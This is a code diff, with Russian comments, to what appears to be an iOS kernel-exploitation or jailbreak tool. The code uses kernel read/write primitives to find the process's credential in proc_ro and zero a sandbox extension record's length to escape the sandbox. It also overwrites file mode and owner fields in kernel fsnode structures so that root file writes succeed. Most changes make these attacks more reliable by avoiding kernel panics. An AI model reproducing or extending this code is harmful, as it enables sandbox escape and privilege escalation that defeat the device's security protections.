@@ -154,14 +154,22 @@ static uint64_t RPKPointerForAccess(uint64_t raw, unsigned bits) {
     return bits == 42 ? (canonical & ~tagMask) | (raw & tagMask) : canonical;
 }
 
+// Диапазон адресов, которые ядро принимает в copy_validate_kernel_addr
+// (osfmk/mach/arm/vm_param.h): 39 бит (KTRR/CTRR) — [0xffffffdc00000000,
+// 0xfffffffbffffffff], 42 бита (ARM_LARGE_MEMORY) — [0xfffffe0000000000,
+// 0xfffffecfffffffff]. Адрес вне диапазона вызывает панику ядра при чтении.
 static BOOL RPKIsKernelPointer(uint64_t value, unsigned bits) {
     uint64_t canonical = RPKCanonicalize(value, bits);
     if (canonical == 0) return NO;
-    uint64_t top = canonical >> 32;
     if (bits == 39) {
-        return top >= UINT64_C(0xffffffc0) && top <= UINT64_C(0xfffffff0);
+        return canonical >= UINT64_C(0xffffffdc00000000) &&
+            canonical <= UINT64_C(0xfffffffbffffffff);
     }
-    return top >= UINT64_C(0xfffffc00) && top <= UINT64_C(0xfffffeff);
+    if (bits == 42) {
+        return canonical >= UINT64_C(0xfffffe0000000000) &&
+            canonical <= UINT64_C(0xfffffecfffffffff);
+    }
+    return NO;
 }
 
 static uint64_t RPKDecodeSMRPointer(uint64_t raw, unsigned bits) {
@@ -171,7 +179,12 @@ static uint64_t RPKDecodeSMRPointer(uint64_t raw, unsigned bits) {
         const uint64_t compact = UINT64_C(0xffffffffffffc000) & ~smrBit;
         const uint64_t pointer = UINT64_C(0xffffffffffffffe0) & ~smrBit;
         if ((value & smrBit) == 0) {
-            if (value) value = (value & compact) | smrBit;
+            if (value) {
+                // Малое число — не указатель: компактная ветка иначе даёт
+                // 0xffffffc000000000 и krw_kreadbuf паникует в copyio.
+                if ((value & UINT64_C(0x3f00000000)) == 0) return 0;
+                value = (value & compact) | smrBit;
+            }
         } else {
             value = (value & pointer) | smrBit;
         }
@@ -182,13 +195,45 @@ static uint64_t RPKDecodeSMRPointer(uint64_t raw, unsigned bits) {
     uint64_t value = raw & mask;
     if ((value & sign) == 0) {
         if (!value) return 0;
-        value = (value & ~UINT64_C(0x3fff) & ~sign) | sign;
+        uint64_t payload = value & ~UINT64_C(0x3fff) & ~sign;
+        if ((payload & UINT64_C(0x1ff00000000)) == 0) return 0;
+        value = payload | sign;
     } else {
         value &= ~UINT64_C(0x1f);
     }
     uint64_t canonical = RPKCanonicalize(value, bits);
     const uint64_t tagMask = UINT64_C(0x0f00000000000000);
     return (canonical & ~tagMask) | (raw & tagMask);
+}
+
+// Кандидаты-указатели из сырого значения поля proc_ro: обычный (в т.ч.
+// ptrauth-подписанный) указатель, SMR-вариант с потерянным знаковым битом и
+// компактное представление Terminus (только для выровненных на 16 КиБ).
+static unsigned RPKPointerCandidates(uint64_t raw, unsigned bits,
+                                     uint64_t *out, unsigned max) {
+    if (!raw || !out || max < 3) return 0;
+    unsigned count = 0;
+    const uint64_t signBit = bits == 42 ? (UINT64_C(1) << 41) : (UINT64_C(2) << 37);
+    uint64_t list[3] = {0, 0, 0};
+    unsigned proposed = 0;
+    list[proposed++] = RPKCanonicalize(raw, bits);
+    if ((raw & signBit) == 0) {
+        uint64_t restored = raw | signBit;
+        if (RPKCanonicalize(restored, bits) == restored) list[proposed++] = restored;
+        if (proposed < 3 && (raw & UINT64_C(0x3fff)) == 0) {
+            list[proposed++] = RPKDecodeSMRPointer(raw, bits);
+        }
+    }
+    for (unsigned i = 0; i < proposed && count < max; ++i) {
+        uint64_t candidate = list[i];
+        if (!candidate || (candidate & 7) || !RPKIsKernelPointer(candidate, bits)) continue;
+        BOOL duplicate = NO;
+        for (unsigned j = 0; j < count; ++j) {
+            if (out[j] == candidate) { duplicate = YES; break; }
+        }
+        if (!duplicate) out[count++] = candidate;
+    }
+    return count;
 }
 
 static BOOL RPKReadRaw(uint64_t address, void *out, size_t size) {
@@ -270,14 +315,20 @@ static BOOL RPKFindOwnCredential(uint64_t proc, unsigned bits,
     if (!RPKReadPointer(procRO, bits, &backref)) return NO;
     if (RPKCanonicalize(backref, bits) != RPKCanonicalize(proc, bits)) return NO;
     uint32_t ownUID = (uint32_t)getuid();
-    for (uint32_t off = 0x10; off <= 0x40; off += 8) {
+    // Сначала документированное смещение p_ucred (0x28), затем остальные слоты
+    // proc_ro на случай изменения раскладки в новых ядрах XNU.
+    uint32_t offsets[16];
+    unsigned offsetCount = 0;
+    offsets[offsetCount++] = 0x28;
+    for (uint32_t off = 0x10; off <= 0x78; off += 8) {
+        if (off != 0x28) offsets[offsetCount++] = off;
+    }
+    for (unsigned oi = 0; oi < offsetCount; ++oi) {
         uint64_t raw = 0;
-        if (!RPKReadU64(procRO + off, &raw)) continue;
-        uint64_t candidates[2] = {
-            RPKDecodeSMRPointer(raw, bits),
-            RPKPointerForAccess(raw, bits),
-        };
-        for (unsigned i = 0; i < 2; ++i) {
+        if (!RPKReadU64(procRO + offsets[oi], &raw)) continue;
+        uint64_t candidates[3] = {0, 0, 0};
+        unsigned count = RPKPointerCandidates(raw, bits, candidates, 3);
+        for (unsigned i = 0; i < count; ++i) {
             uint64_t cred = candidates[i];
             if (!RPKIsKernelPointer(cred, bits)) continue;
             uint32_t uid = 0, ruid = 0;
@@ -363,16 +414,17 @@ static void RPKStandardPath(NSString *input, char *out, size_t outSize) {
     while (length > 1 && out[length - 1] == '/') out[--length] = '\0';
 }
 
-static BOOL RPKClearSandboxRecordLength(uint64_t record, NSString **error) {
-    const uint64_t zero = 0;
+static BOOL RPKWriteSandboxRecordLength(uint64_t record, uint64_t length, NSString **error) {
     for (int attempt = 0; attempt < 6; ++attempt) {
-        if (RPKWriteRaw(record + 0x48, &zero, sizeof(zero))) {
+        if (RPKWriteRaw(record + 0x48, &length, sizeof(length))) {
             uint64_t check = UINT64_MAX;
-            if (RPKReadU64(record + 0x48, &check) && check == 0) return YES;
+            if (RPKReadU64(record + 0x48, &check) && check == length) return YES;
         }
         usleep(150 * 1000);
     }
-    return RPKFailMessage(error, @"не удалось обнулить длину sandbox-записи");
+    return RPKFailMessage(error, length == 0
+        ? @"не удалось обнулить длину sandbox-записи"
+        : @"не удалось восстановить длину sandbox-записи");
 }
 
 static BOOL RPKFSNodeForDescriptor(int fd, const struct stat *expected,
@@ -466,9 +518,11 @@ static BOOL RPKSetFSNodeMode(NSString *path, uint16_t newMode, NSString **error)
     int fd = RPKOpenPathForFSNode(path, &before, &fsnode, error);
     if (fd == -2) return RPKFailMessage(error, [NSString stringWithFormat:@"%@ — символическая ссылка", path]);
     if (fd < 0) return NO;
-    close(fd);
     uint16_t mode = newMode;
-    if (!RPKWriteRaw(fsnode + 0x88, &mode, sizeof(mode))) {
+    // fd держим открытым до конца записи: close() может освободить vnode/fsnode.
+    BOOL wrote = RPKWriteRaw(fsnode + 0x88, &mode, sizeof(mode));
+    close(fd);
+    if (!wrote) {
         return RPKFailMessage(error, [NSString stringWithFormat:@"kwrite(mode %@): %@", path, krw_last_error()]);
     }
     struct stat after;
@@ -625,7 +679,8 @@ BOOL RPKBeginRootFileWrite(NSString * _Nullable * _Nullable errorMessage) {
         gRPKProc = 0;
         return RPKFailMessage(errorMessage, @"своё sandbox-расширение не найдено в kernel-таблице");
     }
-    if (!RPKClearSandboxRecordLength(record, &error)) {
+    const uint64_t ownLength = strlen(ownPath);
+    if (!RPKWriteSandboxRecordLength(record, 0, &error)) {
         releaseFn(ownHandle);
         gRPKProc = 0;
         return RPKFailMessage(errorMessage, error ?: @"не удалось открыть sandbox");
@@ -645,7 +700,13 @@ BOOL RPKBeginRootFileWrite(NSString * _Nullable * _Nullable errorMessage) {
             if ([grantPath isEqualToString:varPath]) varGranted = YES;
         }
     }
-    releaseFn(ownHandle);
+    // Возвращаем длину своей записи до release: освобождать расширение с
+    // обнулённой длиной опасно — sandbox-множество может остаться в
+    // несогласованном состоянии и уронить ядро позже.
+    BOOL ownLengthRestored = RPKWriteSandboxRecordLength(record, ownLength, NULL);
+    if (ownLengthRestored) {
+        releaseFn(ownHandle);
+    }
     if (!varGranted) {
         RPKCleanupRootWriteState();
         gRPKProc = 0;
@@ -701,9 +762,11 @@ BOOL RPKSetFileOwner(NSString *path, uint32_t uid, uint32_t gid,
     int fd = RPKOpenPathForFSNode(path, &before, &fsnode, errorMessage);
     if (fd == -2) return YES;
     if (fd < 0) return NO;
-    close(fd);
     uint64_t owner = (uint64_t)uid | ((uint64_t)gid << 32);
-    if (!RPKWriteRaw(fsnode + 0x80, &owner, sizeof(owner))) {
+    // fd держим открытым до конца записи: close() может освободить vnode/fsnode.
+    BOOL wrote = RPKWriteRaw(fsnode + 0x80, &owner, sizeof(owner));
+    close(fd);
+    if (!wrote) {
         return RPKFailMessage(errorMessage, [NSString stringWithFormat:
             @"kwrite(owner %@): %@", path, krw_last_error()]);
     }
